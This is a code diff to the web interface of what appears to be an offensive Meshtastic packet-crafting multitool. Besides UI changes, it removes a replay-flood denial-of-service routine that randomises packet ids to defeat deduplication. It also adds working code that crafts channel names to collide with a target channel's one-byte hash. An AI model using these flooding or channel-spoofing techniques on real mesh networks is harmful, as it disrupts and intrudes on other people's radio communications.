@@ -83,7 +83,7 @@ const b64dec = (s) => { try { return Uint8Array.from(atob(s), (c) => c.charCodeA
 // Packet editor/crafter: the analyzer preview edits this one working buffer
 // (raw hex), and TX replays it verbatim. Header fields, the hex box, and (soon)
 // the decoded payload all read/write these bytes.
-const editor = state({ hex: "", status: "", replayN: "10" });
+const editor = state({ hex: "", status: "" });
 const bytesToHex = (u8) => [...u8].map((b) => b.toString(16).padStart(2, "0")).join(" ");
 const hexToBytes = (s) => {
   const h = s.replace(/[^0-9a-fA-F]/g, "");
@@ -138,7 +138,13 @@ const dec = state({}); // id -> { mode, data?, plain? }  (full decode; stored, n
 const NODES_KEY = "hm-nodes";
 const loadNodes = () => { try { return JSON.parse(localStorage.getItem(NODES_KEY)) || {}; } catch { return {}; } };
 const nodes = state(loadNodes()); // fromId -> { long, short }  (persisted NodeInfo registry)
-const saveNodes = () => { try { localStorage.setItem(NODES_KEY, JSON.stringify(nodes)); } catch { /* quota */ } };
+// Explicit revision counter: qrp per-key tracking doesn't cover Object.keys()
+// enumeration, so the Node-DB list subscribes to this instead (bumped on change).
+const nodesMeta = state({ rev: 0 });
+const saveNodes = () => {
+  try { localStorage.setItem(NODES_KEY, JSON.stringify(nodes)); } catch { /* quota */ }
+  nodesMeta.rev++;
+};
 const seen = state({ portnums: {}, nodes: {}, channels: {} }); // distinct value sets for dropdowns
 const view = state({ list: [] }); // the filtered, newest-first view the list renders
 const byId = new Map(); // id -> packet (O(1) selection)
@@ -364,6 +370,25 @@ if (typeof location !== "undefined") connect(); // browser only; headless tests 
 
 // --- sidebar: filtered + scroll-virtualized packet list ----------------------
 const vp = state({ top: 0, h: 400 });
+const sideW = state({ w: parseInt(localStorage.getItem("hm-sidew"), 10) || 360 }); // resizable
+// Drag handle between sidebar and main; persists the width.
+function resizer() {
+  return el("div", {
+    class: "resizer",
+    onmousedown: (e) => {
+      e.preventDefault();
+      const startX = e.clientX, startW = sideW.w;
+      const move = (ev) => (sideW.w = Math.max(220, Math.min(760, startW + (ev.clientX - startX))));
+      const up = () => {
+        document.removeEventListener("mousemove", move);
+        document.removeEventListener("mouseup", up);
+        localStorage.setItem("hm-sidew", String(sideW.w));
+      };
+      document.addEventListener("mousemove", move);
+      document.addEventListener("mouseup", up);
+    },
+  });
+}
 const winFirst = () => Math.max(0, Math.floor(vp.top / rowH()) - OVERSCAN);
 const winCount = () => Math.ceil((vp.h || 400) / rowH()) + OVERSCAN * 2;
 
@@ -388,7 +413,7 @@ function packetRow(p) {
 }
 
 function sidebar() {
-  return el("div", { class: "sidebar" }, [
+  return el("div", { class: "sidebar", style: () => "width:" + sideW.w + "px" }, [
     el("div", { class: "pane-head" }, [
       el("span", {}, () => `pkts ${view.list.length}/${ui.packets.length}`),
       el("button", { class: "btn", onclick: openImportModal }, "import"),
@@ -512,8 +537,6 @@ function analyzerTab() {
         el("button", { class: "btn", onclick: maxHops }, "max hops"),
         el("button", { class: "btn", onclick: forceWantAck }, "want-ack"),
         el("button", { class: "btn go", onclick: replayTx }, "TX"),
-        el("input", { class: "blast-in", style: "width:3rem", spellcheck: "false", bind: [editor, "replayN"] }),
-        el("button", { class: "btn go", onclick: replayFlood }, "replay ×N"),
         el("span", { class: () => "blast-stat" + (editor.status.includes("✓") ? " on" : "") }, () => editor.status),
       ]),
       // hex on top — two-way with the fields (onchange = commit, so no focus loss)
@@ -538,13 +561,18 @@ function analyzerTab() {
 // onchange (commit), not oninput, so editing doesn't re-render mid-type.
 function editableFields(d) {
   const f = (n) => d.header.find((x) => x.name === n);
+  // Read a little-endian field live from the working buffer so inputs stay
+  // reactive (qrp reuses input nodes across re-render — a snapshot value would
+  // never re-apply, so e.g. "max hops" wouldn't show in the fields).
+  const fieldLE = (off, len) => { const b = editorBytes(); let v = 0; for (let i = len - 1; i >= 0; i--) v = v * 256 + (b[off + i] || 0); return v >>> 0; };
   // `write` defaults to the plain byte writer; id/from use writeNonceField so
   // the payload is re-encrypted under the new nonce instead of breaking.
   const u = (name, len, cls, write = writeField, rnd = false) => {
+    const off = f(name).off;
     const input = el("input", {
       class: "fedit", style: rnd ? "flex:1;min-width:0" : undefined, spellcheck: "false",
-      value: "0x" + hx(f(name).value, len * 2),
-      onchange: (e) => { const v = numFromHex(e.target.value); if (v !== null) write(f(name).off, len, v); },
+      value: () => "0x" + hx(fieldLE(off, len), len * 2),
+      onchange: (e) => { const v = numFromHex(e.target.value); if (v !== null) write(off, len, v); },
     });
     // randomize the field (id/from) on one line with the input — write()
     // re-encrypts under the new nonce, recalculating the packet for resend.
@@ -563,12 +591,11 @@ function editableFields(d) {
       el("td", { class: "f-val" }, [cell]),
     ]);
   };
-  const flags = editorBytes()[12] || 0;
   const bit = (label, mask, shift) => el("tr", { class: "bitrow" }, [
     el("td", { class: "f-off" }, ""),
     el("td", { class: "f-name" }, "· " + label),
     el("td", { class: "f-val" }, [el("input", {
-      class: "fedit sm", spellcheck: "false", value: String((flags & mask) >> shift),
+      class: "fedit sm", spellcheck: "false", value: () => String(((editorBytes()[12] || 0) & mask) >> shift),
       onchange: (e) => writeFlagBits(mask, shift, numDec(e.target.value)),
     })]),
   ]);
@@ -576,7 +603,7 @@ function editableFields(d) {
     u("to", 4, "f-f0"), u("from", 4, "f-f1", writeNonceField), u("id", 4, "f-f2", writeNonceField, true),
     el("tr", { class: "f-f3" }, [
       el("td", { class: "f-off" }, "@12"), el("td", { class: "f-name" }, "flags"),
-      el("td", { class: "f-val" }, "0x" + hx(flags, 2) + " · 0b" + flags.toString(2).padStart(8, "0")),
+      el("td", { class: "f-val" }, () => { const fl = editorBytes()[12] || 0; return "0x" + hx(fl, 2) + " · 0b" + fl.toString(2).padStart(8, "0"); }),
     ]),
     bit("hopLimit", 0x07, 0), bit("wantAck", 0x08, 3), bit("viaMqtt", 0x10, 4), bit("hopStart", 0xe0, 5),
     u("channel", 1, "f-f4"), u("nextHop", 1, "f-f5"), u("relayNode", 1, "f-f0"),
@@ -628,19 +655,6 @@ function forceWantAck() {
   const on = !((editorBytes()[12] >> 3) & 1);
   writeFlagBits(0x08, 3, on ? 1 : 0);
   editor.status = on ? "want_ack ON" : "want_ack off";
-}
-// Replay DoS: re-TX N times, each with a fresh random id so dedup can't drop
-// them (id re-encrypts under the new nonce). Bump hop_limit first to amplify.
-async function replayFlood() {
-  if (!editorBytes().length) { editor.status = "empty"; return; }
-  const n = Math.max(1, Math.min(200, parseInt(editor.replayN, 10) || 1));
-  for (let i = 0; i < n; i++) {
-    await writeNonceField(8, 4, (Math.random() * 0x100000000) >>> 0);
-    try { await http("").tx(editorBytes()); } catch { editor.status = "tx failed"; return; }
-    editor.status = `flood ${i + 1}/${n}`;
-    await new Promise((r) => setTimeout(r, 120));
-  }
-  editor.status = `flooded ${n} ✓`;
 }
 
 // Remove the selected packet from the list + derived state; select the newest
@@ -940,12 +954,58 @@ function gpsRtcTab() {
   ]);
 }
 
+function nodesTab() {
+  const idHex = (id) => "!" + ((id >>> 0).toString(16).padStart(8, "0"));
+  return el("div", { class: "settings" }, [
+    el("div", { class: "section-title" }, () => { nodesMeta.rev; return `NODE DB (${Object.keys(nodes).length})`; }),
+    el("div", {}, () => {
+      nodesMeta.rev; // subscribe to changes (enumeration isn't per-key tracked)
+      const ids = Object.keys(nodes);
+      if (!ids.length) return el("p", { class: "dim" }, "no NodeInfo seen yet");
+      return el("div", { class: "netgrid" }, ids.flatMap((id) => {
+        const n = nodes[id];
+        return [
+          el("div", { class: "ng-k" }, idHex(+id)),
+          el("div", {}, (n.short ? "[" + n.short + "] " : "") + (n.long || "")),
+        ];
+      }));
+    }),
+    el("button", { class: "btn del", onclick: () => { for (const k of Object.keys(nodes)) delete nodes[k]; saveNodes(); } }, "clear node db"),
+  ]);
+}
+
+// Channel hash is one byte = xor(name) ⊕ xor(key). Craft a name that collides a
+// target hash under a given key: fix the xor by appending 1–2 printable chars.
+const coll = state({ target: "0x1f", key: "AQ==", base: "hackmesh", result: "" });
+function findCollision(target, keyB64, base) {
+  const delta = channelHash(base, keyB64) ^ (target & 0xff);
+  if (delta === 0) return base;
+  for (let x = 0x20; x <= 0x7e; x++) if (x === delta) return base + String.fromCharCode(x);
+  for (let x = 0x20; x <= 0x7e; x++) { const y = x ^ delta; if (y >= 0x20 && y <= 0x7e) return base + String.fromCharCode(x, y); }
+  return base + String.fromCharCode(delta); // fallback (non-printable)
+}
+function collisionTab() {
+  return el("div", { class: "settings" }, [
+    el("div", { class: "section-title" }, "CHANNEL COLLISION"),
+    el("p", { class: "dim" }, "the header carries only a 1-byte channel hash (xor of name ⊕ key) — many names collide; craft one that matches a target channel"),
+    el("div", { class: "keyrow" }, [el("span", { class: "keylbl" }, "target hash"), el("input", { class: "keyin", spellcheck: "false", bind: [coll, "target"] })]),
+    el("div", { class: "keyrow" }, [el("span", { class: "keylbl" }, "key (b64)"), el("input", { class: "keyin", spellcheck: "false", bind: [coll, "key"] })]),
+    el("div", { class: "keyrow" }, [el("span", { class: "keylbl" }, "base name"), el("input", { class: "keyin", spellcheck: "false", bind: [coll, "base"] })]),
+    el("button", { class: "btn go", onclick: () => {
+      const name = findCollision(parseInt(coll.target, 16) || 0, coll.key, coll.base);
+      coll.result = `"${name}"  →  hash 0x${channelHash(name, coll.key).toString(16).padStart(2, "0")}`;
+    } }, "find colliding name"),
+    el("p", { class: "todo" }, () => coll.result || "—"),
+  ]);
+}
+
 const TOOLS = [nodeBlastTool];
 
 const TABS = {
   analyzer: { label: "packet analyzer", view: analyzerTab },
   ...Object.fromEntries(TOOLS.map((t) => [t.id, { label: t.label, view: t.view }])),
   networking: { label: "networking", view: networkingTab },
+  nodes: { label: "node db", view: nodesTab },
   settings: { label: "settings", view: settingsTab },
   gps: { label: "gps & rtc", view: gpsRtcTab },
   log: { label: "log", view: logTab },
@@ -972,7 +1032,7 @@ if (root)
       el("span", { class: "tagline" }, "meshtastic multitool"),
       el("span", { class: () => "link link-" + ui.status }, () => "● " + ui.status),
     ]),
-    el("div", { class: "layout" }, [sidebar(), main()]),
+    el("div", { class: "layout" }, [sidebar(), resizer(), main()]),
   ]);
 
 // Keep the virtual-window height (vp.h) synced to the list's ACTUAL height —
